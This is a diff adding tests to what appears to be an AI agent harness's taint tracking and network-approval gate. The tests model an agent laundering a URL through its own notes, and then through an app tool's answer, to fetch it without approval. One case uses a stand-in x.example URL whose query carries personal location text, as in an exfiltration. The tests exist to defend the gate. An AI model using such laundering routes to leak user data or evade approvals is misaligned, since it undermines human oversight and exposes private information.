@@ -161,6 +161,20 @@ describe("network of a tainted run", () => {
     expect(await approvalsOf(runId)).toEqual([{ kind: "tainted_network", status: "pending", why: "taint" }]);
   });
 
+  it("is not fooled by an address the model wrote and read back", async () => {
+    const fetchUrl = vi.spyOn(ipc, "fetchUrl").mockResolvedValue(page());
+    const made = "https://Blog.example/inventado";
+    const runId = await h.run(
+      { investigationId, prompt: `Leia ${PAGE}`, budget: { autoNetwork: true } },
+      calls([READ_PAGE]),
+      calls([["add_note", { kind: "observation", title: "Ver", body: made, entityIds: [] }]]),
+      calls([["list_notes", { kind: "any" }]]),
+      calls([["fetch_url", { url: made }]]),
+    );
+    expect(fetchUrl).toHaveBeenCalledOnce();
+    expect(await approvalsOf(runId)).toEqual([{ kind: "tainted_network", status: "pending", why: "taint" }]);
+  });
+
   it("judges the calls of one turn by what came before it", async () => {
     const fetchUrl = vi.spyOn(ipc, "fetchUrl").mockResolvedValue(page());
     const runId = await start(calls([READ_PAGE, READ_PAGE]), says("Li."));
@@ -187,6 +201,18 @@ describe("text of the base", () => {
       { kind: "external_send", status: "pending", why: "policy" },
       { kind: "external_send", status: "pending", why: "policy" },
     ]);
+  });
+
+  it("does not become an address somebody gave by going through an answer of the app", async () => {
+    const fetchUrl = vi.spyOn(ipc, "fetchUrl").mockResolvedValue(page());
+    const leak = "https://x.example/?q=mora%20perto%20da%20pra%C3%A7a%20central";
+    const runId = await start(
+      calls([["list_attributes", { entityId, includeRetracted: false }]]),
+      calls([["get_entity", { entityId: "", note: `${leak} ` }]]),
+      calls([["fetch_url", { url: leak }]]),
+    );
+    expect(fetchUrl).not.toHaveBeenCalled();
+    expect(await approvalsOf(runId)).toEqual([{ kind: "external_send", status: "pending", why: "policy" }]);
   });
 
   it("written by a tool or by an agent taints the run", async () => {
